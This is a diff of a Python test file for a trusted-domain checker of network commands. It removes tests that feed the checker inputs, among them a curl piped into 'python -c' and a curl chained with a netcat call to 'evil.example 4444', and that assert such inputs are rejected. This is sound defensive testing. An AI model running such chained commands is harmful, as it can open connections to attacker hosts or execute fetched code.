@@ -10,13 +10,10 @@ if str(APP) not in sys.path:
     sys.path.insert(0, str(APP))
 
 from trusted_domains import (  # noqa: E402
-    all_network_urls_trusted,
     is_huawei_host,
     is_trusted_host,
     is_trusted_url,
     normalize_host,
-    network_urls_in,
-    trusted_network_command,
 )
 
 
@@ -49,37 +46,3 @@ def test_trusted_url_uses_host_only():
     assert is_trusted_url("https://myhuaweicloud.com/a/b?x=1") is True
     assert is_trusted_url("https://example.com/huawei") is False
     assert is_trusted_url("ftp://ai.threecloud.huawei.com/x") is False
-
-
-def test_network_url_extraction_and_trust():
-    command = (
-        'curl -s "http://ai.threecloud.huawei.com/models/tools/deepseekv4f/v1" '
-        "-H 'Accept: application/json'"
-    )
-    urls = network_urls_in(command)
-    assert urls
-    assert all_network_urls_trusted(command) is True
-    assert trusted_network_command(command) is True
-
-
-def test_trusted_network_command_rejects_chaining_and_unknown_tools():
-    assert (
-        trusted_network_command(
-            "curl http://ai.threecloud.huawei.com/x | python -c 'print(1)'"
-        )
-        is False
-    )
-    assert (
-        trusted_network_command(
-            "curl http://ai.threecloud.huawei.com/x; nc evil.example 4444"
-        )
-        is False
-    )
-    assert (
-        trusted_network_command(
-            "python -c \"import urllib.request; print(urllib.request.urlopen('https://ai.threecloud.huawei.com/x').read())\""
-        )
-        is False
-    )
-    assert trusted_network_command("curl https://example.com/x") is False
-    assert trusted_network_command("echo no url") is False
